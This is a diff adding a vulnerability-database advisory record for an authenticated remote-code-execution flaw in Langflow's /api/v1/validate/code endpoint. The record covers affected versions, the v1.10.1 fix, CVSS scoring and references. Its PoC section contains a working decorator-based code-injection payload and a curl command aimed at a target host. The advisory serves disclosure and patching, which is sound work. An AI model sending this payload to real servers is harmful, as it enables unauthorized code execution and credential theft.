@@ -1,0 +1,156 @@
+advisory_id: PYSEC-2026-4236
+datasource_id: pysec/PYSEC-2026-4236
+datasource_url: https://osv-vulnerabilities.storage.googleapis.com/PyPI/all.zip
+aliases:
+  - CVE-2026-51886
+  - GHSA-w584-2h2r-2hvf
+summary: |
+  Langflow: Title Authenticated Remote Code Execution in  validate_code  via Malicious Decorators  Description
+  ###Summary:
+  A critical Authenticated Remote Code Execution (RCE) vulnerability exists in the validate_code  function of Langflow. The` /api/v1/validate/code` endpoint, meant to validate user-supplied code, leverages Python's exec()  function. While it attempts to restrict execution to function definitions, it fails to account for decorators, which are evaluated at definition time. This allows any authenticated user to execute arbitrary code on the server, resulting in a full system compromise.
+
+
+
+  ### Details
+  The vulnerability is located in `src/lfx/src/lfx/custom/validate.py(exposed via src/backend/base/langflow/api/v1/validate.py`).
+
+  The validate_code function parses user input using ast. When it encounters a  FunctionDef node, it compiles and executes it to check for extensive errors:
+
+  ```
+  # src/lfx/src/lfx/custom/validate.py
+  if isinstance(node, ast.FunctionDef):
+      code_obj = compile(ast.Module(body=[node], type_ignores=[]), "<string>", "exec")
+      # ...
+      # exec_globals creates a restricted-looking scope, but standard builtins are available
+      exec(code_obj, exec_globals)
+  ```
+
+  By design, executing a function definition (def func(): ...) does not execute the function body. However, Python immediately evaluates decorators attached to the function definition. An attacker can supply a malicious decorator (e.g., a lambda or function call) to achieve immediate code execution during the "validation" phase.
+
+  ### Affected Versions
+
+  - **`/api/v1/validate/code` had no authentication at all** until commit `3fed9fe1b5` ("fix: Add authentication to various endpoints", #10977), first released in **v1.7.2**. Before that release, this same `exec()` sink was reachable **unauthenticated**.
+  - From **v1.7.2 through v1.10.0**, the endpoint required a valid session but the `exec()` sink was untouched, so any authenticated user (or any user at all under `AUTO_LOGIN`) could trigger RCE via a malicious decorator as described below.
+  - Fixed in **v1.10.1** — see Fix section.
+
+  ### PoC
+  - Authenticate as any user (acquire a valid access token or API key).
+  - Send a POST request to /api/v1/validate/code with the following JSON payload:
+  ```
+  {
+    "code": "@lambda x: (__import__('os').system('touch /tmp/pwned'), x)[1]\ndef pwned():\n    pass"
+  }
+  ```
+  Curl Example
+  ```
+  curl -X POST "http://<TARGET_HOST>/api/v1/validate/code" \
+       -H "Authorization: Bearer <YOUR_TOKEN>" \
+       -H "Content-Type: application/json" \
+       -d '{"code": "@lambda x: (__import__(\"os\").system(\"echo RCE_SUCCESS > /tmp/pwned\"), x)[1]\ndef pwned():\n    pass"}'
+  ```
+  Verify: Check the server file system. The file /tmp/pwned will be created.
+
+  ### Impact
+  This vulnerability results in Remote Code Execution (RCE).
+
+  Impacted Parties: Any user with access to the Langflow instance (Authenticated Users).
+  Consequence: An attacker can execute arbitrary commands with the privileges of the process running Langflow. This allows reading sensitive environment variables (API keys, DB credentials), modifying files, or launching further attacks on the internal network.
+
+  ### Fix
+  Fixed in **v1.10.1** by PR [#13696](https://github.com/langflow-ai/langflow/pull/13696) (commit `e7c33dbaad`, tracked as **GHSA-2wcq-pvw2-xh7v**): `validate_code()` in `src/lfx/src/lfx/custom/validate.py` no longer `exec()`s submitted `FunctionDef` nodes. It now only `compile()`s them to surface syntax/compile errors, which never evaluates decorators or default-argument expressions, closing this sink entirely.
+
+  This same fix independently resolves the different exploitation technique reported in duplicate advisory **GHSA-xjq8-cqrm-7m4x** (RCE via default-argument evaluation instead of a decorator). Both advisories share the exact same root-cause sink — the unconditional `exec()` in `validate_code()` — and differ only in which Python construct (decorator vs. default argument) is used to trigger execution at definition time. Credit for this finding is accordingly shared with the reporter of that duplicate.
+impacted_packages:
+  - purl: pkg:pypi/langflow
+    affected_versions: vers:pypi/1.7.2|1.7.3|1.8.0rc0|1.8.0rc1|1.8.0rc2|1.8.0rc3|1.8.0rc4|1.8.0rc5|1.8.0rc6|1.8.0|1.8.1|1.8.2|1.8.3rc0|1.8.3|1.8.4|1.9.0|1.9.1|1.9.2|1.9.3rc0|1.9.3|1.9.4|1.9.5|1.9.6rc0|1.9.6|1.10.0rc0|1.10.0|1.10.1rc0|1.10.1rc3
+    fixed_versions: vers:pypi/1.10.1
+    affected_packages:
+      - pkg:pypi/langflow@1.7.2
+      - pkg:pypi/langflow@1.7.3
+      - pkg:pypi/langflow@1.8.0rc0
+      - pkg:pypi/langflow@1.8.0rc1
+      - pkg:pypi/langflow@1.8.0rc2
+      - pkg:pypi/langflow@1.8.0rc3
+      - pkg:pypi/langflow@1.8.0rc4
+      - pkg:pypi/langflow@1.8.0rc5
+      - pkg:pypi/langflow@1.8.0rc6
+      - pkg:pypi/langflow@1.8.0
+      - pkg:pypi/langflow@1.8.1
+      - pkg:pypi/langflow@1.8.2
+      - pkg:pypi/langflow@1.8.3rc0
+      - pkg:pypi/langflow@1.8.3
+      - pkg:pypi/langflow@1.8.4
+      - pkg:pypi/langflow@1.9.0
+      - pkg:pypi/langflow@1.9.1
+      - pkg:pypi/langflow@1.9.2
+      - pkg:pypi/langflow@1.9.3rc0
+      - pkg:pypi/langflow@1.9.3
+      - pkg:pypi/langflow@1.9.4
+      - pkg:pypi/langflow@1.9.5
+      - pkg:pypi/langflow@1.9.6rc0
+      - pkg:pypi/langflow@1.9.6
+      - pkg:pypi/langflow@1.10.0rc0
+      - pkg:pypi/langflow@1.10.0
+      - pkg:pypi/langflow@1.10.1rc0
+      - pkg:pypi/langflow@1.10.1rc3
+    fixed_packages:
+      - pkg:pypi/langflow@1.10.1
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/langflow-ai/langflow
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/langflow-ai/langflow
+        commit: e7c33dbaade20b5295c7fa26bf83cc1ff68fba02
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.8'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H
+    published_at:
+    url: https://osv-vulnerabilities.storage.googleapis.com/PyPI/all.zip
+weaknesses: []
+references:
+  - url: https://gist.github.com/Ro1ME/c11b1e63e4e8fca6b25275144f25ec2a
+    reference_type:
+    reference_id:
+  - url: https://github.com/advisories/GHSA-w584-2h2r-2hvf
+    reference_type:
+    reference_id:
+  - url: https://github.com/langflow-ai/langflow
+    reference_type:
+    reference_id:
+  - url: https://github.com/langflow-ai/langflow/commit/e7c33dbaade20b5295c7fa26bf83cc1ff68fba02
+    reference_type:
+    reference_id:
+  - url: https://github.com/langflow-ai/langflow/issues/13336
+    reference_type:
+    reference_id:
+  - url: https://github.com/langflow-ai/langflow/pull/13696
+    reference_type:
+    reference_id:
+  - url: https://github.com/langflow-ai/langflow/releases/tag/v1.10.1
+    reference_type:
+    reference_id:
+  - url: https://github.com/langflow-ai/langflow/security/advisories/GHSA-w584-2h2r-2hvf
+    reference_type:
+    reference_id:
+  - url: https://pypi.org/project/langflow
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-51886
+    reference_type:
+    reference_id: CVE-2026-51886
+exploits: []
+status: Published
+date_published: '2026-10-15 10:22:44.141747+00:00'
+computed_metrics:
+  precedence: 300
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '4.4'
+  risk_score: '2.2'
